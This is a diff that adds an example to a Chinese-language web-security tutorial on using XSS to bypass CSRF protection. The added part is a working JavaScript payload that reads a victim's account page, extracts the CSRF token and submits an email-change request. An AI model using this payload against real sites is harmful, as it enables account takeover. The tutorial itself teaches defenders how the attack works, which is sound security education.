@@ -117,7 +117,21 @@ XSS 使攻击者能够在网站上完成几乎所有合法用户能做的事情�
 这种攻击方式将 XSS（用来窃取 CSRF 令牌）与 CSRF 通常针对的功能结合在一起。传统 CSRF 是一种“单向”漏洞，攻击者可以诱使受害者发送请求但无法看到响应，而 XSS 则支持“双向”通信。这使得攻击者既能发送任意请求，又能读取响应，从而形成一种绕过反 CSRF 防御的混合攻击。
 （CSRF 令牌对 XSS 无效，因为 XSS 允许攻击者直接从响应中读取令牌值。）
 
-
+## 例4：利用 XSS 绕过 CSRF 防御
+```js
+<script>
+var req = new XMLHttpRequest();
+req.onload = handleResponse;
+req.open('get','/my-account',true);
+req.send();
+function handleResponse() {
+    var token = this.responseText.match(/name="csrf" value="(\w+)"/)[1];
+    var changeReq = new XMLHttpRequest();
+    changeReq.open('post', '/my-account/change-email', true);
+    changeReq.send('csrf='+token+'&email=test@test.com')
+};
+</script>
+```
 ## 不同情境下的反射 XSS
 反射跨站脚本有许多不同的类型。应用响应中所反射数据的位置决定了利用该数据所需的有效载荷类型，也可能影响漏洞的影响。
 
